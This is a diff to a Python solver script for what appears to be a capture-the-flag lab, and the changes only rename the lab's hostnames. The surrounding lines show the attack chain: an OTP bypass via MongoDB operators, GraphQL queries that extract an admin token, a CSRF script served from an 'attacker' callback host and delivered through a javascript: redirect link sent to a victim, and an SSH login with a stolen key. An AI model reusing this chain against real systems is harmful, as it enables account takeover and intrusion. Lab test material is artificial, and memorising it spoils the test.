@@ -18,9 +18,9 @@ import paramiko
 import requests
 from playwright.sync_api import sync_playwright
 
-API = "http://internal-api.graph.trytopwn.test"
-SPA = "http://internal.graph.trytopwn.test"
-PUBLIC = "http://graph.trytopwn.test"
+API = "http://internal-api.graph.ttp"
+SPA = "http://internal.graph.ttp"
+PUBLIC = "http://graph.ttp"
 CALLBACK_HOST = "attacker"
 CALLBACK_PORT = 8088
 MANIFEST = json.loads(Path("/opt/test/manifest.json").read_text())["flags"]
@@ -210,7 +210,7 @@ def main():
         wait_for_http(PUBLIC + "/")
         for internal_port in (27017, 8080, 9851):
             try:
-                probe = socket.create_connection(("graph.trytopwn.test", internal_port), timeout=1.5)
+                probe = socket.create_connection(("graph.ttp", internal_port), timeout=1.5)
                 probe.close()
                 raise AssertionError("Internal service unexpectedly reachable directly: " + str(internal_port))
             except OSError:
@@ -231,7 +231,7 @@ def main():
 
         # Complete the real registration flow, then test an ordinary invalid
         # OTP followed by the native MongoDB operator-object verification flaw.
-        email = "student@graph.trytopwn.test"
+        email = "student@graph.ttp"
         username = "student"
         password = "GraphLab!2026-Student"
         code_response = requests.post(API + "/api/code", json={"email": email}, timeout=10).json()
@@ -266,7 +266,7 @@ def main():
             page.wait_for_url("**/dashboard", timeout=20000)
 
             inbox = page.evaluate("""async () => {
-              const r = await fetch('http://internal-api.graph.trytopwn.test/graphql', {
+              const r = await fetch('http://internal-api.graph.ttp/graphql', {
                 method: 'POST', credentials: 'include',
                 headers: {'Content-Type':'application/json'},
                 body: JSON.stringify({query:'query { inbox { id text } }'})
@@ -280,7 +280,7 @@ def main():
                 return
 
             me = page.evaluate("""async () => {
-              const r = await fetch('http://internal-api.graph.trytopwn.test/graphql', {
+              const r = await fetch('http://internal-api.graph.ttp/graphql', {
                 method: 'POST', credentials: 'include',
                 headers: {'Content-Type':'application/json'},
                 body: JSON.stringify({query:'query { me { admin adminToken } }'})
@@ -292,7 +292,7 @@ def main():
 
 
             tasks = page.evaluate("""async () => {
-              const r = await fetch('http://internal-api.graph.trytopwn.test/graphql', {
+              const r = await fetch('http://internal-api.graph.ttp/graphql', {
                 method: 'POST', credentials: 'include',
                 headers: {'Content-Type':'application/json'},
                 body: JSON.stringify({
@@ -305,7 +305,7 @@ def main():
             require("errors" not in tasks and tasks["data"]["tasks"], "Could not discover the review user's task record")
 
             missing_tasks = page.evaluate("""async () => {
-              const r = await fetch('http://internal-api.graph.trytopwn.test/graphql', {
+              const r = await fetch('http://internal-api.graph.ttp/graphql', {
                 method: 'POST', credentials: 'include',
                 headers: {'Content-Type':'application/json'},
                 body: JSON.stringify({
@@ -332,7 +332,7 @@ def main():
             }
             callback_state.csrf_body = (
                 "var xhr=new XMLHttpRequest();" +
-                "xhr.open('POST','http://internal-api.graph.trytopwn.test/graphql',true);" +
+                "xhr.open('POST','http://internal-api.graph.ttp/graphql',true);" +
                 "xhr.withCredentials=true;" +
                 "xhr.setRequestHeader('Content-Type','text/plain');" +
                 "xhr.send(" + json.dumps(json.dumps(csrf_body, separators=(",", ":"))) + ");"
@@ -341,12 +341,12 @@ def main():
             redirect_js = "javascript:document.write('<script src=\\\"http://" + CALLBACK_HOST + ":" + str(CALLBACK_PORT) + "/csrf.js\\\"><\\/script>')"
             malicious_link = PUBLIC + "/?redirect=" + urllib.parse.quote(redirect_js, safe=":")
             sent = page.evaluate("""async ({link}) => {
-              const r = await fetch('http://internal-api.graph.trytopwn.test/graphql', {
+              const r = await fetch('http://internal-api.graph.ttp/graphql', {
                 method: 'POST', credentials: 'include',
                 headers: {'Content-Type':'application/json'},
                 body: JSON.stringify({
                   query:'mutation Send($to:String!,$text:String!){sendMessage(to:$to,text:$text){id}}',
-                  variables:{to:'larry@graph.trytopwn.test',text:link}
+                  variables:{to:'larry@graph.ttp',text:link}
                 })
               });
               return r.json();
@@ -407,7 +407,7 @@ def main():
             ssh = paramiko.SSHClient()
             ssh.set_missing_host_key_policy(paramiko.AutoAddPolicy())
             ssh.connect(
-                hostname="graph.trytopwn.test",
+                hostname="graph.ttp",
                 port=22,
                 username="user",
                 pkey=private_key,
